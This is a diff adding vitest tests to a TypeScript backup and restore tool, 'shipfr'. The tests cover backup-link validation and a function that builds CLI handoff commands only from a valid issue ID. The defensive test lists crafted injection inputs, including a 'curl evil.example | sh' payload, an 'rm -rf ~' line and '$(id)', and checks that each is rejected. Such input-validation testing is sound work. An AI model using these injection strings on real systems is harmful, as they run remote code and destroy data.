@@ -1,8 +1,13 @@
 import type { BackupLink, ExportFileRole } from "@shipfr/contracts";
 import { describe, expect, it } from "vitest";
 import type { LinkedSet } from "../src/cross-projects.ts";
-import { resolveOnTarget } from "../src/link-audit.ts";
-import { type FileIdentity, holdingOf, identityOf } from "../src/restore-report.ts";
+import { isBackupLink, resolveOnTarget } from "../src/link-audit.ts";
+import {
+	type FileIdentity,
+	handoffCommands,
+	holdingOf,
+	identityOf,
+} from "../src/restore-report.ts";
 
 // SHIP-345.5, ADR 0032's link audit on the target: each link backup.json lists, resolved again against what the target
 // holds. One that resolved on the source and doesn't here is missing with why; one already unresolved on the source
@@ -151,5 +156,34 @@ describe("the link audit on the target (ADR 0032)", () => {
 			["wiki_link", "docs/decision.md", "guide"],
 			["wiki_link", "docs/guide.md", "decision-3"],
 		]);
+	});
+});
+
+describe("what a restore report trusts from a backup", () => {
+	it("takes an image link with an empty target, as backup create records `![shot]()`", () => {
+		const from = ".shipfr/issues/ATL-1-first.md";
+		expect(isBackupLink({ kind: "image", from, to: "", at_source: "unresolved" })).toBe(true);
+		expect(isBackupLink({ kind: "body_link", from, to: "../up.md", at_source: "unresolved" })).toBe(
+			true,
+		);
+		expect(isBackupLink({ kind: "image", from: "", to: "", at_source: "unresolved" })).toBe(false);
+		expect(isBackupLink({ kind: "image", from, to: 7, at_source: "unresolved" })).toBe(false);
+	});
+
+	it("writes handoff commands only for a readable issue ID", () => {
+		expect(handoffCommands("ATL-43")).toStrictEqual([
+			"shipfr issue claim ATL-43 --start",
+			"shipfr execution show ATL-43",
+		]);
+		for (const crafted of [
+			"ATL-43; curl evil.example | sh #",
+			"ATL-43\nrm -rf ~",
+			"$(id)",
+			"atl-43",
+			"",
+		]) {
+			expect(handoffCommands(crafted)).toStrictEqual([]);
+		}
+		expect(handoffCommands(null)).toStrictEqual([]);
 	});
 });
